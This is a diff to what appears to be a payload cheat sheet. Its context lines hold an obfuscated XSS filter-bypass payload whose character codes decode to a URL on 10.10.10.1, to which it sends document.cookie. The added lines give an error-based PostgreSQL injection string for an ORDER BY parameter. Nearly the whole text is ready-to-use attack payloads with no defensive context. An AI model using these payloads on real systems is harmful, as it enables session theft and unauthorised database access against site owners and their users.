@@ -19,3 +19,6 @@ after hex-decode
 
 # xss filter bypass
 <button autofocus onfocus=window.location=String.fromCharCode(104,116,116,112,58,47,47,49,48,46,49,48,46,49,48,46,49,47,49,46,112,104,112)+document+String.fromCharCode(46)+cookie>Base64</button>
+
+# error-based postgresql
+order=,(select cast(version() as numeric)) ASC
